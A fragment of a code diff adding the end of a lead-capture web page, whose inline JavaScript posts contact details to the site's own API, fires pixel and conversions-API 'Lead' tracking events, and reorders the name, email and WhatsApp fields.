+            fetch('/api/insta/lead', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                keepalive: true,
+                body: corpoLead
+            }).then(function (r) {
+                if (r && r.ok) { try { localStorage.removeItem('insta_lead_pendente'); } catch (e) {} }
+            }).catch(function () {});
+        } catch (e) {}
+
+        // Fire Lead event (Pixel + CAPI, deduped) now enriched with email/phone/name.
+        try {
+            var leadEventId = (typeof window.newEventId === 'function')
+                ? window.newEventId('lead')
+                : ('lead_' + Date.now());
+            if (typeof trackInstaEvent === 'function') {
+                trackInstaEvent('Lead', { content_name: 'Report Contact', content_ids: [TARGET] }, leadEventId);
+            }
+            if (typeof sendCAPIEvent === 'function') {
+                sendCAPIEvent('Lead', { content_name: 'Report Contact', content_ids: [TARGET] }, leadEventId);
+            }
+        } catch (e) {}
+
+        // Don't wait on network — proceed quickly for good UX.
+        setTimeout(goNext, 650);
+    });
+})();
+</script>
+    <script src="/aff/shared/js/email-validate.js" defer></script>
+    <script>
+    /* FIELD_ORDER_V1: ordem Nome → Email → WhatsApp (igual o funil de WhatsApp). */
+    (function(){ try { var n=document.getElementById('lcName'), e=document.getElementById('lcEmail'); if(!n||!e) return; var ng=n.closest('.lc-field'), eg=e.closest('.lc-field'); if(ng&&eg&&eg.parentNode&&ng!==eg.previousElementSibling){ eg.parentNode.insertBefore(ng,eg); try{n.setAttribute('autofocus','autofocus');}catch(_){} } } catch(_){} })();
+    </script>
+</body>
+</html>
